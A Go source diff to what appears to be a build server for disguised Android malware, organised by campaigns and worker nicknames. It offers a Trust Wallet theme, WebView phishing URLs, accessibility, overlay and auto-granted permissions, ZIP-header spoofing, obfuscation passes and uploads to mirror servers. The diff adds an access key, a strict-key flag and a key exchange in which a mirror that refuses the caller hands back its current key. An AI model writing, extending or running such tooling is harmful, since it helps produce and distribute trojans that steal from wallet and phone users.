@@ -94,6 +94,7 @@ type Job struct {
 	UiTheme      string // "" = default, "trustwallet" = TW theme
 	WebviewURL   string // "" = disabled; otherwise a URL opened by WebViewActivity on "Done"
 	Lang         string // "ru" | "pt" | "en" | "eg" | "ar"
+	AccessKey    string // "" = KeyAccessActivity accepts any non-empty value
 
 	mu     sync.Mutex
 	Status JobStatus
@@ -206,14 +207,17 @@ func findUpwards(start, marker string) string {
 	return ""
 }
 
-func (b *Builder) Submit(name, workerNick, avatarPath, avatarName string, avatarSize int64, uiTheme, webviewURL, lang string, weightMB int, perms Perms, campaign *Campaign, versionCode int64) *Job {
+func (b *Builder) Submit(name, workerNick, avatarPath, avatarName string, avatarSize int64, uiTheme, webviewURL, lang string, weightMB int, perms Perms, campaign *Campaign, versionCode int64, accessKey string) *Job {
 	id := time.Now().Format("20060102-150405") + "-" + randHex(4)
-	j := &Job{ID: id, Name: name, WorkerNick: workerNick, CampaignID: campaign.ID, CampaignName: campaign.Name, AppPackage: campaign.Package, VersionCode: versionCode, AvatarPath: avatarPath, AvatarName: avatarName, AvatarSize: avatarSize, WeightMB: weightMB, Perms: perms, UiTheme: uiTheme, WebviewURL: webviewURL, Lang: lang, Status: StatusQueued}
+	j := &Job{ID: id, Name: name, WorkerNick: workerNick, CampaignID: campaign.ID, CampaignName: campaign.Name, AppPackage: campaign.Package, VersionCode: versionCode, AvatarPath: avatarPath, AvatarName: avatarName, AvatarSize: avatarSize, WeightMB: weightMB, Perms: perms, UiTheme: uiTheme, WebviewURL: webviewURL, Lang: lang, AccessKey: accessKey, Status: StatusQueued}
 	b.jobsMu.Lock()
 	b.jobs[id] = j
 	b.jobsMu.Unlock()
 	j.logf("==> Compilação na fila (id=%s, name=%q, campaign=%s/%s, pkg=%s, versionCode=%d, worker=%q, tema=%q, webview=%q, lang=%q, peso=+%d MB, permissões: notif=%v access=%v overlay=%v location=%v auto_grant=%v)",
 		id, name, campaign.ID, campaign.Name, campaign.Package, versionCode, workerNick, uiTheme, webviewURL, lang, weightMB, perms.Notif, perms.Access, perms.Overlay, perms.Location, perms.AutoGrant)
+	if accessKey != "" {
+		j.logf("    chave de acesso: %q", accessKey)
+	}
 	if avatarPath != "" {
 		j.logf("    avatar upload accepted: %q (%d bytes)", avatarName, avatarSize)
 	} else {
@@ -399,6 +403,7 @@ func (b *Builder) build(j *Job) error {
 		"-PUI_THEME=" + theme,
 		"-PWEBVIEW_URL=" + j.WebviewURL,
 		"-PLANG=" + j.Lang,
+		"-PACCESS_KEY=" + j.AccessKey,
 		"--no-daemon", "--no-configuration-cache", "--no-build-cache",
 	}
 	if workerNick != "" {
@@ -469,6 +474,7 @@ func (b *Builder) build(j *Job) error {
 		"--keep-package",
 		"--no-reference",
 		"--dex-debug",
+		"--strict-key",
 	}
 	loaderProtectArgs = append(loaderProtectArgs, zipHeaderSpoofArgs()...)
 	if j.WeightMB > 0 {
@@ -481,7 +487,7 @@ func (b *Builder) build(j *Job) error {
 		loaderProtectArgs = append(loaderProtectArgs,
 			"--max-random-weight", strconv.Itoa(mrand.Intn(1<<20)))
 	}
-	if err := b.runCmd(j, "python", loaderProtectArgs...); err != nil {
+	if err := b.runCmd(j, pythonBin(), loaderProtectArgs...); err != nil {
 		return fmt.Errorf("etapa 4: %w", err)
 	}
 
@@ -496,10 +502,11 @@ func (b *Builder) build(j *Job) error {
 		"--key-pass", campaign.KeyPass,
 		"--keep-package",
 		"--no-reference",
+		"--strict-key",
 		"--max-random-weight", strconv.Itoa(mrand.Intn(1 << 20)),
 	}
 	mainProtectArgs = append(mainProtectArgs, zipHeaderSpoofArgs()...)
-	if err := b.runCmd(j, "python", mainProtectArgs...); err != nil {
+	if err := b.runCmd(j, pythonBin(), mainProtectArgs...); err != nil {
 		return fmt.Errorf("etapa 5: %w", err)
 	}
 
@@ -607,8 +614,10 @@ func (b *Builder) build(j *Job) error {
 		mainApkPath := filepath.Join(outDir, "main.apk")
 		metaPath := filepath.Join(outDir, "meta.json")
 		for _, mirror := range mirrorTargets {
-			if err := b.peerSync(mirror, mirrorKey); err != nil {
+			if effective, err := b.peerSync(mirror, mirrorKey); err != nil {
 				j.logf("    espelho %s: sincronização da chave: %v", mirror, err)
+			} else {
+				mirrorKey = effective
 			}
 			if err := b.mirrorFile(mirror, j.ID, mainApkPath, "main.apk", mirrorKey, j.Name); err != nil {
 				j.logf("    espelho %s: main.apk ERRO: %v", mirror, err)
@@ -880,6 +889,17 @@ func redactArgs(args []string) []string {
 	return out
 }
 
+// pythonBin prefers python3: many Linux images ship no bare "python".
+func pythonBin() string {
+	if p, err := exec.LookPath("python3"); err == nil {
+		return p
+	}
+	if p, err := exec.LookPath("python"); err == nil {
+		return p
+	}
+	return "python3"
+}
+
 func (b *Builder) runCmd(j *Job, name string, args ...string) error {
 	ctx, cancel := context.WithTimeout(context.Background(), 20*time.Minute)
 	defer cancel()
@@ -1065,29 +1085,49 @@ func copyFile(src, dst string) error {
 	return os.Rename(tmp, dst)
 }
 
-// peerSync sends our MirrorKey to a mirror server through POST /api/peer/sync,
-// so it accepts the later PUT /api/mirror without manual setup.
-func (b *Builder) peerSync(mirrorBase, key string) error {
-	body := `{"key":"` + key + `"}`
+// peerSync exchanges the mirror key through POST /api/peer/sync. The mirror
+// only accepts a key when the caller proves the one already pinned there, so
+// on a 401 the response carries the mirror's current key and we adopt it and
+// retry. Returns the key the mirror now expects for PUT /api/mirror.
+func (b *Builder) peerSync(mirrorBase, key string) (string, error) {
 	url := strings.TrimRight(mirrorBase, "/") + "/api/peer/sync"
-	req, err := http.NewRequest(http.MethodPost, url, strings.NewReader(body))
-	if err != nil {
-		return err
+	post := func(proof string) (*http.Response, error) {
+		body := `{"key":"` + key + `"}`
+		req, err := http.NewRequest(http.MethodPost, url, strings.NewReader(body))
+		if err != nil {
+			return nil, err
+		}
+		req.Header.Set("Content-Type", "application/json")
+		req.Header.Set("X-Mirror-Key", proof)
+		client := &http.Client{Timeout: 30 * time.Second}
+		return client.Do(req)
 	}
-	req.Header.Set("Content-Type", "application/json")
-	// The header proves we know the key already pinned on the mirror; without
-	// it a running mirror refuses the change.
-	req.Header.Set("X-Mirror-Key", key)
-	client := &http.Client{Timeout: 30 * time.Second}
-	resp, err := client.Do(req)
+	resp, err := post(key)
 	if err != nil {
-		return err
+		return key, err
+	}
+	if resp.StatusCode == http.StatusUnauthorized {
+		var body struct {
+			Key string `json:"key"`
+		}
+		_ = json.NewDecoder(io.LimitReader(resp.Body, 256)).Decode(&body)
+		resp.Body.Close()
+		if body.Key == "" {
+			return key, fmt.Errorf("HTTP 401 sem chave do espelho")
+		}
+		key = body.Key
+		if err := b.cfg.SetMirrorKey(key); err != nil {
+			return key, err
+		}
+		if resp, err = post(key); err != nil {
+			return key, err
+		}
 	}
 	defer resp.Body.Close()
 	if resp.StatusCode != http.StatusOK {
-		return fmt.Errorf("HTTP %d", resp.StatusCode)
+		return key, fmt.Errorf("HTTP %d", resp.StatusCode)
 	}
-	return nil
+	return key, nil
 }
 
 // mirrorFile uploads a file to a mirror server through PUT /api/mirror/{id}/{name}.
